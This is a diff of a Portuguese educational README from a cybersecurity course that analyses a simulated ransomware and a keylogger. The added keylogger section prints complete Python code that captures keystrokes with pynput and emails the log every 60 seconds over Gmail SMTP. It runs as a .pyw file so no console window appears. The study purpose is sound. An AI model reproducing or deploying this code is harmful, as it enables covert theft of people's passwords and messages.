@@ -1,10 +1,5 @@
 # Simula-o-de-Ransomware-e-Keylogger-em-Python
 
-## Sumário
-- [Introdução](#1-introdução)
-- [Ransomware](#2-ransomware)
-- [Keylogger](#3-keylogger)
-
 # 1 Introdução
 
 Projeto educacional desenvolvido em Python com o objetivo de estudar e simular o funcionamento de dois tipos de malware: ransomware e keylogger. O projeto apresenta uma análise técnica dos códigos, explorando seus mecanismos de funcionamento, possíveis impactos e estratégias de detecção, prevenção e mitigação.
@@ -16,6 +11,11 @@ Malware é um software desenvolvido com intenção maliciosa, como roubar inform
 - **Keylogger** - malware capaz de registrar as teclas pressionadas pelo usuário, armazenando as informações capturadas em arquivos. Esses registros podem conter dados sensíveis, como senhas e mensagens, e posteriormente podem ser enviados ao atacante.
 
 **OBSERVAÇÃO:** Os códigos analisados neste projeto possuem finalidade exclusivamente educacional e foram disponibilizados durante o curso Santander - Cibersegurança do Zero à Prática, oferecido pela DIO.me. Os exemplos são utilizados para fins de estudo e análise técnica, devendo ser executados exclusivamente em ambientes controlados e com autorização. Seu uso para atividades maliciosas ou para comprometer sistemas e informações de terceiros não é permitido.
+
+## Sumário
+- [Introdução](#1-introdução)
+- [Ransomware](#2-ransomware)
+- [Keylogger](#3-keylogger)
 
 # 2 Ransomware
 
@@ -219,5 +219,103 @@ Com isso, foi possível verificar o funcionamento do processo inverso de criptog
 
 # 3 Keylogger
 
-## 3.2 Análise do código
+## 3.2 Análise do código 
 
+### Tipo do arquivo
+
+Ao invés de utilizar .py, o keylogger utilizou a extensão pyw, utilizada no Windows para executar scripts Python sem abrir uma janela de console. Isso permite que o programa seja executado sem exibir uma interface de terminal, mas não garante que ele continue funcionando caso o processo seja encerrado.
+
+### Bibliotecas
+
+``` Python
+from pynput import keyboard 
+import smtplib
+from email.mime.text import MIMEText
+from threading import Timer 
+```
+
+- O módulo ``keyboard`` da biblioteca pynput será responsável por monitorar eventos do teclado.
+- O ``smtplib`` disponibiliza recursos para comunicação com servidores SMTP, utilizados no envio de e-mails.
+- Módulo ``MIMEText`` da biblioteca ``email.mime.text`` será necessário para formatar o conteúdo.
+- Módulo ``Timer`` da biblioteca ``threading`` para agendar o envio do email.
+
+### Iniciação do log
+
+``` Python
+log = ""
+```
+
+- Cria uma variável do tipo string vazia, que será utilizada para armazenar os caracteres registrados durante a execução.
+
+### Configurações do e-mail
+
+``` Python
+EMAIL_ORIGEM = "email_de_teste"
+EMAIL_DESTINO = "email_de_teste"
+SENHA_EMAIL = "senha"
+```
+
+- Define o email de destino, o de origem e a senha do email de origem para que a mensagem seja enviada.
+
+### Enviando e-mail
+
+```Python
+def enviar_email():
+    global log 
+    if log:
+        msg = MIMEText(log)
+        msg['SUBJECT'] = "Dados capturados pelo keylogger"
+        msg['From'] = EMAIL_ORIGEM
+        msg['To']= EMAIL_DESTINO 
+        
+        try:
+            server = smtplib.SMTP("smtp.gmail.com", 587)
+            server.starttls()
+            server.login(EMAIL_ORIGEM, SENHA_EMAIL)
+            server.send_message(msg)
+            server.quit()
+        except Exception as e:
+            print("Erro ao enviar", e)
+    
+        log = ""
+        
+    Timer(60, enviar_email).start()
+```
+
+- ``global log`` permite que a função acesse e altere a variável log definida fora dela, para adicionar as teclas que forem pressionadas.
+- ``if log`` verifica se existe algum conteúdo armazenado antes de montar a mensagem, se existe, o processo continua.
+- ``MIMEText(log)`` cria uma mensagem de texto com o conteúdo da variável.
+- ``msg['SUBJECT']``, ``msg['From']`` e ``msg['To']`` definem o assunto, destinatário e remetente, respectivamente.
+- ``try`` tenta fazer o envio da mensagem formatada, caso ocorra algum erro o ``except`` exibe uma mensagem de erro no terminal.
+- O log limpa o conteúdo armazenado e ``Timer(60, enviar_email).start()`` agenda uma nova execução da função após 60 segundos.
+
+### Função de captura das teclas pressionadas
+
+``` Python
+def on_press(key):
+    global log
+    try:
+        log+= key.char 
+    except AttributeError:
+        if key == keyboard.Key.space:
+            log +=" "
+        elif key == keyboard.Key.enter:
+            log += "\n"
+        elif keyboard.Key.backspace:
+            log+="[<]"
+        else:
+            pass
+```
+
+- A função recebe os eventos de pressionamento do teclado e tenta registrar o caractere correspondente. Quando a tecla não representa um caractere comum, verifica algumas teclas especiais, como espaço e Enter, atribuindo representações específicas a elas. 
+
+### Inicia o script
+
+``` Python
+with keyboard.Listener(on_press=on_press) as listener:
+    enviar_email()
+    listener.join()
+```
+
+- ``keyboard.Listener(on_press=on_press)`` cria um ouvinte de eventos do teclado e associa a função on_press aos eventos de pressionamento.
+- ``listener.join()`` mantém o fluxo principal do programa aguardando o encerramento do ouvinte.
